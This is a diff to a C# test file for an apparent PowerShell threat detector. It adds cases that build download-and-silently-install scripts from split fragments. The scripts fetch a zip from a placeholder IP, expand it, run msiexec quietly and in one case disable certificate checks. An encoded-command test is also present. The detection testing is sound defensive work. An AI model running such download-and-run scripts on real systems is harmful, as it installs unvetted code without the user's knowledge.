@@ -274,6 +274,19 @@ internal static class ScriptBrainTests
         var module = ScriptTransfer.Analyze("function Get-Outil {\r\n" + Deliver("http://203.0.113.90:8090", " -WindowStyle Hidden", "") + "}\r\n", fromFile: true);
         truth($"Script en marche : le même, vu pendant son exécution ({live?.Score ?? 0}, dans une fonction {module?.Score ?? 0})", live is { Score: >= 80 } && module is { Score: <= 60 }, "arrêté ; pause seulement s'il ne fait que définir une fonction");
 
+        // Labo du 27/12 (n° 24) : l'adresse est dans une liste, le programme dans une archive ; le script installe ce qu'il y trouve.
+        string Packed(string address, string open, string run) => S("[Net.ServicePoint", "Manager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12\r\n$zip=Join-Path $env:TEMP 'essai_download.zip'\r\n",
+            "$dossier=Join-Path $env:APPDATA 'essai'\r\n$urls=@(\r\n  '", address, "/lot/a'\r\n)\r\nforeach($u in $urls){\r\n  try { $wc=New-Object Net.Web", "Client\r\n    $wc.Download", "File($u,$zip) }",
+            " catch { Invoke-Web", "Request -Uri $u -Out", "File $zip -UseBasicParsing }\r\n}\r\n", open, "$msi=Get-ChildItem $dossier -Recurse -Filter *.msi | Select-Object -First 1\r\n", run);
+        string opened = S("Expand-", "Archive -LiteralPath $zip -DestinationPath $dossier -Force\r\n");
+        string installs = S("$arg='/i \"' + $msi.FullName + '\" /qn /norestart'\r\nStart-", "Process msiexec.exe -ArgumentList $arg -Wait\r\n");
+        Caught("archive prise à une adresse en chiffres, installée sans rien montrer", Packed("https://203.0.113.90", opened, installs), "verification.ps1");
+        Caught("archive prise sans vérifier le certificat du serveur", S("[Net.ServicePoint", "Manager]::ServerCertificate", "ValidationCallback={$true}\r\n") + Packed("https://203.0.113.90", opened, S("Start-", "Process $msi.FullName\r\n")), "controle.ps1");
+        Doubted("archive prise à une adresse en chiffres, programme lancé normalement", Packed("https://203.0.113.90", opened, S("Start-", "Process $msi.FullName\r\n")), "outil.ps1");
+        Calm("archive prise à une adresse en chiffres, seulement ouverte", Packed("https://203.0.113.90", opened, "Write-Host $msi.Name\r\n"), "donnees.ps1");
+        Calm("archive du réseau local, installée en silence", Packed("https://192.168.1.20", opened, installs), "deploiement.ps1");
+        Calm("archive d'un éditeur, installée en silence", Packed("https://essai.invalid", opened, installs), "installation.ps1");
+
         // Commande encodée : ce qu'elle cache est déplié aussi (labo du 18/12 : fichier .bat dont la commande n'était que notée).
         string encoded = Convert.ToBase64String(Encoding.Unicode.GetBytes(picked));
         var line = CommandLineAnalyzer.Analyze(engine.Rules, @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", S("powershell.exe -nop -", "enc ") + encoded, @"C:\Windows\System32\cmd.exe");
